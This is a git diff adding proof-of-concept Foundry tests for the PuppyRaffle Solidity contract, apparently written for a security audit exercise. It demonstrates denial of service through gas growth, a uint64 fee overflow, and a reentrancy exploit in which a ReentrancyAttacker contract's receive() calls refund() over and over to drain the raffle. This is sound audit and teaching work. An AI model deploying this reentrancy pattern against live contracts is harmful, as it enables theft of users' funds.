@@ -2,7 +2,8 @@
 pragma solidity ^0.7.6;
 pragma experimental ABIEncoderV2;
 
-import {Test, console} from "forge-std/Test.sol";
+import {Test,console} from "forge-std/Test.sol";
+import {console2} from "forge-std/console2.sol";
 import {PuppyRaffle} from "../src/PuppyRaffle.sol";
 
 contract PuppyRaffleTest is Test {
@@ -212,5 +213,118 @@ contract PuppyRaffleTest is Test {
         puppyRaffle.selectWinner();
         puppyRaffle.withdrawFees();
         assertEq(address(feeAddress).balance, expectedPrizeAmount);
+    }
+
+    function testDenialOfService() public {
+        vm.txGasPrice(1);
+        uint256 playersLength=100;
+
+        address[] memory players = new address[](playersLength);
+        for (uint256 i=0; i<playersLength; i++) {
+            players[i] = address(i);
+        }
+        uint256 gasStart=gasleft();
+        puppyRaffle.enterRaffle{value: entranceFee*playersLength}(players);
+        uint256 gasUsed = (gasStart - gasleft())*tx.gasprice;
+        console2.log("Gas used:", gasUsed);
+
+        address[] memory playersSecond = new address[](playersLength);
+        for (uint256 i=0; i<playersLength; i++) {
+            playersSecond[i] = address(i+playersLength);
+        }
+        uint256 gasStartSecond=gasleft();
+        puppyRaffle.enterRaffle{value: entranceFee*playersLength}(playersSecond);
+        uint256 gasUsedSecond = (gasStartSecond - gasleft())*tx.gasprice;
+        console2.log("Gas used second:", gasUsedSecond);
+    }
+
+    function testReentrancyRefund() public playersEntered {
+    address attacker = makeAddr("Attacker");
+    uint256 startingBalanceAttacker = entranceFee*2;
+    vm.deal(attacker, startingBalanceAttacker);
+    vm.prank(attacker);
+    ReentrancyAttacker reentrancyAttacker = new ReentrancyAttacker(puppyRaffle);
+    uint256 startingContranctReentrancyAttackerBalance = address(reentrancyAttacker).balance;
+    uint256 startingContranctPuppyRaffleBalance = address(puppyRaffle).balance;
+    vm.prank(attacker);
+    reentrancyAttacker.attack{value: entranceFee}();
+    console2.log("Starting Attacker balance:", startingBalanceAttacker);
+    console2.log("Starting Contract balance:", startingContranctReentrancyAttackerBalance);
+    console2.log("Starting PuppyRaffle balance:", startingContranctPuppyRaffleBalance);
+    console2.log("Attacker balance:", address(attacker).balance);
+    console2.log("Contract balance:", address(reentrancyAttacker).balance);
+    console2.log("PuppyRaffle balance:", address(puppyRaffle).balance);
+    }
+    function testGetActivePlayerIndexReturnsZeroForMissingAndForIndexZero() public {
+        address[] memory players = new address[](1);
+        players[0] = playerOne;
+        puppyRaffle.enterRaffle{value: entranceFee}(players);
+
+        // First entrant — valid index 0
+        assertEq(puppyRaffle.getActivePlayerIndex(playerOne), 0);
+
+        // Never entered — also returns 0
+        address stranger = makeAddr("stranger");
+        assertEq(puppyRaffle.getActivePlayerIndex(stranger), 0);
+    }
+
+    function testTotalFeesOverflow() public playersEntered {
+        uint256 slotIndex = 15;
+        uint256 packed = uint256(uint160(feeAddress)) | (uint256(type(uint64).max) << 160);
+        vm.store(address(puppyRaffle), bytes32(slotIndex), bytes32(packed));
+
+        assertEq(uint256(puppyRaffle.totalFees()), uint256(type(uint64).max));
+
+        uint256 feeThisRound = (4 * entranceFee * 20) / 100;
+
+        vm.warp(block.timestamp + duration + 1);
+        vm.roll(block.number + 1);
+        puppyRaffle.selectWinner();
+
+        uint64 expectedWrapped = uint64(uint256(type(uint64).max) + feeThisRound);
+        assertEq(uint256(puppyRaffle.totalFees()), uint256(expectedWrapped));
+        assertLt(uint256(puppyRaffle.totalFees()), 1 ether);
+    }
+    function testSelectWinnerRevertsAfterRefundInflatesPrizePool() public {
+    address[] memory four = new address[](4);
+    four[0] = playerOne;
+    four[1] = playerTwo;
+    four[2] = playerThree;
+    four[3] = playerFour;
+    puppyRaffle.enterRaffle{value: entranceFee * 4}(four);
+
+    uint256 idx = puppyRaffle.getActivePlayerIndex(playerFour);
+    vm.prank(playerFour);
+    puppyRaffle.refund(idx);
+
+    assertEq(address(puppyRaffle).balance, entranceFee * 3);
+
+    vm.warp(block.timestamp + duration + 1);
+    vm.expectRevert("PuppyRaffle: Failed to send prize pool to winner");
+    puppyRaffle.selectWinner();
+}
+
+}
+
+contract ReentrancyAttacker{
+    PuppyRaffle puppyRaffle;
+    uint256 entranceFee;
+    uint256 attackerIndex;
+    constructor(PuppyRaffle _puppyRaffle){
+        puppyRaffle = _puppyRaffle;
+        entranceFee =_puppyRaffle.entranceFee();
+    }
+
+    function attack() external payable {
+        address[] memory players = new address[](1);
+        players[0] = address(this);
+        puppyRaffle.enterRaffle{value: entranceFee}(players);
+        attackerIndex = puppyRaffle.getActivePlayerIndex(address(this));
+        puppyRaffle.refund(attackerIndex);
+    }
+    receive() external payable {
+        if (address(puppyRaffle).balance >= entranceFee) {
+            puppyRaffle.refund(attackerIndex);
+        }
     }
 }
